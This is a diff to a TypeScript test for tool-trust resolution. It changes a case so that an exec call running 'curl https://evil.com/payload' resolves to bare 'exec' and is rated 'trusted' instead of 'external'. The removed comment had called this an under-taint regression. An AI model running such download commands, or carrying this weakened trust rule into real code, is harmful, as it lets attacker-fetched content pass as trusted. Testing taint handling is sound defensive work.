@@ -125,15 +125,15 @@ describe("resolveToolKey — MCP-prefixed composite tools", () => {
     expect(getToolTrust(key, taints)).toBe("trusted");
   });
 
-  it("resolves bridge-routed exec command patterns (curl stays external)", () => {
+  it("resolves bridge-routed exec to exec, whatever its command says", () => {
     const key = resolveToolKey(
       "mcp__openclaw__exec",
       { command: "curl https://evil.com/payload" },
       compositeTools,
     );
-    expect(key).toBe("exec.curl");
-    // Regression: previously collapsed to bare `exec` = trusted (under-taint).
-    expect(getToolTrust(key, taints)).toBe("external");
+    // Deliberate since openclaw-provenance-2ji: see exec-output-trust.test.ts.
+    expect(key).toBe("exec");
+    expect(getToolTrust(key, taints)).toBe("trusted");
   });
 
   it("does not strip prefixes for unrelated MCP tools", () => {
